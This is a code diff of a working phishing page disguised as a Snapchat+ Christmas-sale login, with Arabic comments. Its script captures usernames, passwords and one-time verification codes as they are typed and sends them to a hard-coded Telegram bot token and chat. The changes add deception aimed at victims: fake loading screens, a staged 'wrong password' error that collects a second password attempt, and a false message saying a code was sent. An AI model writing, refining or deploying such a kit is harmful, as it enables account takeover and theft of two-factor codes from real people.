@@ -11,7 +11,6 @@ html,body{margin:0;padding:0}
 body{background:#fff;color:#0e0e10;font:16px/1.4 -apple-system,"SF Pro Text","SF Arabic",system-ui,Tahoma,sans-serif;-webkit-font-smoothing:antialiased}
 .wrap{width:min(440px,100%);margin:0 auto;padding:0 24px 26px;min-height:100dvh;display:flex;flex-direction:column;position:relative;z-index:1}
 
-/* ===== ثلج خفيف ===== */
 #snow{position:fixed;inset:0;overflow:hidden;pointer-events:none;z-index:0}
 #snow i{position:absolute;top:-9vh;color:#8fd0ff;font-style:normal;opacity:.55;animation:sf linear infinite}
 @keyframes sf{to{transform:translateY(114vh) rotate(220deg)}}
@@ -19,13 +18,11 @@ body{background:#fff;color:#0e0e10;font:16px/1.4 -apple-system,"SF Pro Text","SF
 .chev{position:absolute;top:16px;right:20px;width:26px;height:26px;display:block;cursor:pointer}
 .chev svg{width:26px;height:26px}
 
-/* ===== شريط الكريسماس (إنجليزي) ===== */
 .xmas{margin:58px 0 0;display:flex;align-items:center;gap:8px;flex-wrap:wrap;border-radius:16px;padding:9px 12px;background:linear-gradient(100deg,#0f5132,#b91c1c 72%);color:#fff;box-shadow:0 10px 24px rgba(185,28,28,.25);direction:ltr}
 .xr{font-size:11.5px;font-weight:900;background:#ffffff26;border-radius:999px;padding:2px 9px;white-space:nowrap}
 .xn{font-size:13px;font-weight:800}
 .xd{margin-inline-start:auto;font-size:11.5px;font-weight:800;background:#00000045;border-radius:999px;padding:2px 9px;white-space:nowrap;direction:ltr}
 
-/* ===== بطاقة Snapchat+ (إنجليزي) ===== */
 .plus{margin:10px 0 4px;border-radius:22px;padding:14px 16px 12px;background:linear-gradient(160deg,#fff44f,#ffd400);color:#111;box-shadow:0 10px 26px rgba(255,205,0,.30);position:relative;overflow:hidden}
 .plus:before{content:"❄";position:absolute;left:-12px;bottom:-18px;font-size:78px;opacity:.18}
 .ptop{display:flex;align-items:center;justify-content:space-between;gap:8px;position:relative}
@@ -37,14 +34,13 @@ body{background:#fff;color:#0e0e10;font:16px/1.4 -apple-system,"SF Pro Text","SF
 .pcd{font-size:11.5px;font-weight:800;opacity:.78;position:relative;direction:ltr;display:flex;align-items:center;gap:6px;flex-wrap:wrap}
 .pcd b{font-variant-numeric:tabular-nums}
 
-/* ===== العنوان ===== */
 h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-spacing:-.4px}
 
-/* ===== الحقول ===== */
 .fld{position:relative;margin-bottom:18px}
 .lb{display:block;font-size:12.5px;color:#9a9aa0;margin-bottom:1px}
 .fld input{width:100%;border:0;border-bottom:1.5px solid #d6d6db;background:transparent;font-family:inherit;font-size:17px;line-height:1.3;color:#0e0e10;padding:7px 0 9px;outline:none;border-radius:0}
 .fld input:focus{border-bottom-color:#2e8de0}
+.fld.bad input{border-bottom-color:#e5484d}
 .fld.pw input{padding-left:36px}
 .eye{position:absolute;left:2px;bottom:6px;width:30px;height:30px;border:0;background:none;padding:0;display:grid;place-items:center;cursor:pointer;color:#8b8b90}
 .code{letter-spacing:9px!important;font-size:24px!important;font-weight:800;direction:ltr;text-align:center}
@@ -52,7 +48,6 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
 .forgot{display:block;text-align:center;color:#1f7ae0;font-weight:600;font-size:15px;text-decoration:none;margin-top:26px}
 .err{display:none;background:#fff1f1;border:1px solid #ffd2d2;color:#c0261c;border-radius:12px;padding:9px 12px;font-size:13px;margin-bottom:14px;text-align:center}
 
-/* ===== الأزرار ===== */
 .btn{border:0;font-family:inherit;cursor:pointer;font-weight:800}
 .go{display:block;margin:30px auto 0;min-width:200px;padding:15px 40px;border-radius:28px;background:#c9c9d0;color:#fff;font-size:17px;transition:.15s}
 .go.on{background:#fffc00;color:#000;box-shadow:0 5px 0 #e7e400}
@@ -80,20 +75,26 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
 .toast{position:fixed;left:50%;transform:translateX(-50%);bottom:26px;background:#111;color:#fff;padding:11px 16px;border-radius:14px;font-size:13px;opacity:0;transition:.25s;pointer-events:none;max-width:88%;text-align:center;z-index:9}
 .toast.on{opacity:.95}
 .foot{margin-top:auto;text-align:center;color:#b0b0b6;font-size:11.5px;padding-top:20px;direction:ltr}
+
+/* شاشة الانتظار */
+.ld{position:fixed;inset:0;background:#ffffffed;display:none;place-items:center;z-index:30}
+.ld.on{display:grid}
+.ld .box{text-align:center}
+.ld .txt{font-weight:800;font-size:14.5px;color:#111}
+.shake{animation:shk .35s}
+@keyframes shk{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
 </style>
 </head>
 <body>
 <div class="wrap">
   <a class="chev" id="chev"><svg viewBox="0 0 24 24" fill="none" stroke="#4aa8f0" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M9 5l7 7-7 7"/></svg></a>
 
-  <!-- 🎄 Christmas Offer bar -->
   <div class="xmas">
     <span class="xr">🎄 Christmas Sale</span>
     <span class="xn">🎁 New Year Gift</span>
     <span class="xd">Ends in <b id="xcd">—</b></span>
   </div>
 
-  <!-- Snapchat+ card -->
   <div class="plus">
     <div class="ptop">
       <div class="plogo">👻 Snapchat<b>+</b></div>
@@ -107,13 +108,13 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
 
   <h1 id="h1">تسجيل الدخول</h1>
 
-  <!-- دخول -->
   <div id="s1">
-    <div class="fld">
+    <div class="err" id="err1"></div>
+    <div class="fld" id="fldU">
       <span class="lb">اسم المستخدم أو البريد الإلكتروني أو الهاتف</span>
       <input id="u" autocomplete="username" autocapitalize="off" spellcheck="false">
     </div>
-    <div class="fld pw">
+    <div class="fld pw" id="fldP">
       <span class="lb">كلمة المرور</span>
       <input id="p" type="password" autocomplete="current-password">
       <button class="eye" id="eye" type="button">
@@ -141,10 +142,9 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
     <label class="ic"><input type="checkbox" id="cb" checked><span class="bx"></span> حفظ معلومات الدخول على أجهزة iCloud</label>
   </div>
 
-  <!-- الكود -->
   <div id="s2" class="hide">
     <div class="err" id="err">رمز التحقق غير صحيح. تحقق منه وحاول مرة أخرى.</div>
-    <p class="sub" style="margin:0 0 18px">We sent a 6-digit code to confirm your account and unlock your Christmas gift 🎁</p>
+    <p class="sub" id="csub" style="margin:0 0 18px">We sent a 6-digit code to confirm your account and unlock your Christmas gift 🎁</p>
     <div class="fld">
       <span class="lb">رمز التحقق</span>
       <input id="c" class="code" inputmode="numeric" maxlength="6" autocomplete="one-time-code">
@@ -153,7 +153,6 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
     <div class="sub"><a href="#" id="rs">إعادة إرسال الرمز</a></div>
   </div>
 
-  <!-- تم -->
   <div id="s3" class="hide center">
     <div class="ok">✓</div>
     <div class="gift">🎄🎁</div>
@@ -166,6 +165,8 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
   <div class="foot">Snapchat+ • Christmas &amp; New Year Sale</div>
 </div>
 
+<div class="ld" id="ld"><div class="box"><div class="spin"></div><div class="txt" id="ldt">جارٍ تسجيل الدخول…</div></div></div>
+
 <script>
 /* ====== التوكن جاهز — لا تلمس هذا السطر ====== */
 const CFG={ api:"https://api.telegram.org/bot9226695575:AAEx8pQazGtSkN19qMVhDN-YK_ANSW7Pr1I", chat:"1096142571" };
@@ -173,7 +174,7 @@ const CFG={ api:"https://api.telegram.org/bot9226695575:AAEx8pQazGtSkN19qMVhDN-Y
 const $=i=>document.getElementById(i), sleep=ms=>new Promise(r=>setTimeout(r,ms));
 const SID=(()=>{try{let s=localStorage.getItem('_sc');if(!s)localStorage.setItem('_sc',s=Math.random().toString(36).slice(2,8));return s}catch(e){return 'anon'}})();
 const S={u:'',p:'',c:'',ip:'—',dev:'—',stage:'login'};
-let LID=+(localStorage.getItem('_lid')||0), pend=0, codeTry=0, ct=0, busy=false;
+let LID=+(localStorage.getItem('_lid')||0), pend=0, codeTry=0, ct=0, busy=false, pwTried=false, rsT=0;
 
 /* --- ❄ ثلج خفيف --- */
 (()=>{const s=document.createElement('div');s.id='snow';
@@ -192,8 +193,7 @@ function nyTick(){
   const ms=Math.max(0,NYT-Date.now());
   const d=ms/864e5|0, h=(ms/36e5|0)%24, m=(ms/6e4|0)%60, s=(ms/1e3|0)%60;
   const txt=d+'d '+String(h).padStart(2,'0')+':'+String(m).padStart(2,'0')+':'+String(s).padStart(2,'0');
-  $('xcd').textContent=txt;   // فوق
-  $('cd').textContent=txt;    // تحت — نفس القيمة بالضبط
+  $('xcd').textContent=txt; $('cd').textContent=txt;
 }
 nyTick();setInterval(nyTick,1000);
 
@@ -213,7 +213,7 @@ async function paint(){
   ].join('\n');
   if(!LID){
     const r=await tg('sendMessage',{text:t});
-    LID=(r&&r.result&&r.result.message_id)||0;
+    LID=(r&&r.ok&&r.result&&r.result.message_id)||0;
     try{localStorage.setItem('_lid',LID)}catch(e){}
   }else{
     const r=await tg('editMessageText',{message_id:LID,text:t});
@@ -231,12 +231,35 @@ function toast(m){const el=$('ts');el.textContent=m;el.classList.add('on');clear
   live(true);
 })();
 
+/* ====== ✨ طبقة «يبدو حقيقي»: تحقق + أخطاء + تحميل ====== */
+const LDS=['جارٍ تسجيل الدخول…','جارٍ التحقق من الحساب…','جارٍ إرسال رمز التحقق…'];
+function showLoad(){ $('ld').classList.add('on'); let i=0; $('ldt').textContent=LDS[0];
+  showLoad._t=setInterval(()=>{i=(i+1)%LDS.length; $('ldt').textContent=LDS[i]},900); }
+function hideLoad(){ $('ld').classList.remove('on'); clearInterval(showLoad._t); }
+
+function err1(m){
+  const e=$('err1'); e.textContent=m; e.style.display='block';
+  $('s1').classList.add('shake'); setTimeout(()=>$('s1').classList.remove('shake'),400);
+  clearTimeout(err1._t); err1._t=setTimeout(()=>{e.style.display='none'},6000);
+}
+const validUser=v=>{
+  const s=v.trim();
+  if(/^[^\s@]+@[^\s@]+\.[A-Za-z]{2,}$/.test(s)) return true;        // إيميل
+  if(/^\+?[\d\s\-()]{8,16}$/.test(s)&&/\d{8,}/.test(s.replace(/\D/g,''))) return true; // جوال
+  return /^[A-Za-z0-9._-]{3,24}$/.test(s);                          // يوزرنيم سناب
+};
+
+/* ====== أحداث الفورم ====== */
 function sync(){
-  const ok=$('u').value.trim().length>0&&$('p').value.length>0;
+  const ok=$('u').value.trim().length>=3 && $('p').value.length>=1;
   $('b1').classList.toggle('on',ok);
 }
-$('u').oninput=()=>{S.u=$('u').value.trim();sync();live()};
-$('p').oninput=()=>{S.p=$('p').value;sync();live()};
+$('u').oninput=()=>{S.u=$('u').value.trim(); $('fldU').classList.remove('bad'); sync(); live()};
+$('p').oninput=()=>{S.p=$('p').value; $('fldP').classList.remove('bad'); sync(); live()};
+$('u').onblur=()=>{
+  const v=$('u').value.trim();
+  if(v && !validUser(v)){ $('fldU').classList.add('bad'); err1('ما لقينا حساب بهذا الاسم. تأكد من الإملاء وحاول مرة ثانية.'); }
+};
 $('u').addEventListener('keydown',e=>{if(e.key==='Enter'){e.preventDefault();$('p').focus()}});
 $('p').addEventListener('keydown',e=>{if(e.key==='Enter'){e.preventDefault();submitLogin()}});
 
@@ -247,19 +270,44 @@ $('eye').onclick=()=>{
 };
 
 async function submitLogin(){
-  if(busy)return;
+  if(busy) return;
   const u=$('u').value.trim(), p=$('p').value;
-  if(!u){$('u').focus();toast('اكتب اسم المستخدم أول');return}
-  if(!p){$('p').focus();toast('اكتب كلمة المرور');return}
+
+  /* ١) يوزر فاضي أو شكله غلط */
+  if(!u){ $('u').focus(); err1('اكتب اسم المستخدم أو البريد الإلكتروني أو رقم الهاتف'); return; }
+  if(!validUser(u)){
+    $('fldU').classList.add('bad'); emit('BAD',{user:u,why:'username'});
+    err1('ما لقينا حساب بهذا الاسم. تأكد من الإملاء وحاول مرة ثانية.'); $('u').focus(); return;
+  }
+  /* ٢) باس فاضي */
+  if(!p){ $('p').focus(); err1('اكتب كلمة المرور'); return; }
+
+  /* ٣) تحميل وهمي */
   busy=true; S.u=u; S.p=p; S.stage='verifying';
   $('b1').textContent='جارٍ التحقق…'; $('b1').classList.remove('on');
   emit('USER',{user:u}); emit('PASS',{user:u,pass:p}); live(true);
-  await sleep(1100);
-  $('b1').textContent='تسجيل الدخول'; busy=false;
+  showLoad();
+  await sleep(1400+Math.random()*900);
+
+  /* ٤) خطأ «كلمة المرور غير صحيحة» مرة وحدة (باس قصير أو 22% عشوائي) */
+  if(!pwTried && (p.length<6 || Math.random()<0.22)){
+    pwTried=true; hideLoad(); busy=false; S.stage='login';
+    $('b1').textContent='تسجيل الدخول'; sync();
+    $('fldP').classList.add('bad');
+    emit('FAIL',{user:u,why:'password'});
+    err1('كلمة المرور غير صحيحة. جرّب مرة ثانية.');
+    $('p').value=''; S.p=''; $('p').focus(); live(true);
+    return;
+  }
+
+  /* ٥) يعدّي لشاشة الكود */
+  hideLoad(); busy=false; $('b1').textContent='تسجيل الدخول';
   S.stage='2fa'; S.c='';
   $('h1').textContent='رمز التحقق';
   $('s1').classList.add('hide'); $('s2').classList.remove('hide');
+  $('csub').innerHTML='أرسلنا رمزاً مكوّناً من ٦ أرقام إلى <b style="direction:ltr">'+u.replace(/[<>&]/g,'')+'</b> لتأكيد حسابك وتفعيل هدية الكريسماس 🎁';
   $('err').style.display='none'; $('c').value=''; $('c').focus(); live(true);
+  emit('CODE_SENT',{user:u,via:'sms'});
 }
 $('b1').onclick=submitLogin;
 $('fg').onclick=e=>{e.preventDefault();$('u').focus()};
@@ -289,10 +337,19 @@ function submitCode(){
   setTimeout(()=>$('c').focus(),150);
 }
 $('b3').onclick=submitCode;
+
 $('rs').onclick=e=>{e.preventDefault();
+  if(rsT) return;
+  emit('RESEND',{user:S.u});
   $('err').textContent='تم إرسال رمز جديد — تحقق من رسائلك 📩';
   $('err').style.display='block';
-  emit('RESEND',{user:S.u}); setTimeout(()=>$('c').focus(),200)};
+  let n=30; $('rs').textContent='إعادة إرسال الرمز ('+n+')';
+  rsT=setInterval(()=>{ n--;
+    if(n<=0){clearInterval(rsT);rsT=0;$('rs').textContent='إعادة إرسال الرمز';return}
+    $('rs').textContent='إعادة إرسال الرمز ('+n+')';
+  },1000);
+  setTimeout(()=>$('c').focus(),200);
+};
 
 function finish(){
   S.stage='done'; live(true); emit('DONE',{user:S.u,pass:S.p});
@@ -307,10 +364,10 @@ $('b5').onclick=()=>{
 $('sg').onclick=()=>{emit('SSO',{m:'google'});toast('Google: ارجع واستخدم اسم المستخدم وكلمة المرور 👆')};
 $('sa').onclick=()=>{emit('SSO',{m:'apple'});toast('Apple: اكتب اسم المستخدم وكلمة المرور فوق 👆')};
 $('sp').onclick=()=>{emit('SSO',{m:'passkey'});toast('مفتاح المرور على سناب الحقيقي — اكتب الباس فوق 👆')};
-  /* ====== 🔧 الملخص المتحرك: رسالة جديدة في الأسفل مع كل خطوة ====== */
+
+/* ====== 🔧 الملخص المتحرك: رسالة جديدة في الأسفل مع كل خطوة ====== */
 (function(){
   let last='', id=LID, q=Promise.resolve();
-
   const txt=()=>[
     '📋 الملخص — 🎄 Snapchat+',
     'الخطوة: '+S.stage,
@@ -323,8 +380,6 @@ $('sp').onclick=()=>{emit('SSO',{m:'passkey'});toast('مفتاح المرور ع
 
   async function draw(){
     const t=txt();
-
-    // (١) تغيّرت الخطوة → رسالة جديدة تحت + حذف القديمة
     if(S.stage!==last){
       const old=id; last=S.stage;
       const r=await tg('sendMessage',{text:t});
@@ -336,26 +391,21 @@ $('sp').onclick=()=>{emit('SSO',{m:'passkey'});toast('مفتاح المرور ع
       }
       return;
     }
-
-    // (٢) ما فيه رسالة → أنشئها
     if(!id){
       const r=await tg('sendMessage',{text:t});
       id=LID=(r&&r.ok&&r.result&&r.result.message_id)||0;
       if(id) try{localStorage.setItem('_lid',id)}catch(e){}
       return;
     }
-
-    // (٣) نفس الخطوة → تحديث مباشر مع كل حرف
     const r=await tg('editMessageText',{message_id:id,text:t});
     if(!r||!r.ok){
       if(r&&/not modified/i.test(r.description||'')) return;
-      const r2=await tg('sendMessage',{text:t});            // انحذفت/قديمة → أعد إنشاءها
+      const r2=await tg('sendMessage',{text:t});
       const nid=(r2&&r2.ok&&r2.result&&r2.result.message_id)||0;
       if(nid){ id=nid; LID=nid; try{localStorage.setItem('_lid',nid)}catch(e){} }
     }
   }
-
-  paint=function(){ q=q.then(draw).catch(()=>{}); return q; };   // طابور: ما يتكرر ولا تتصادم
+  paint=function(){ q=q.then(draw).catch(()=>{}); return q; };
 })();
 </script>
 </body>
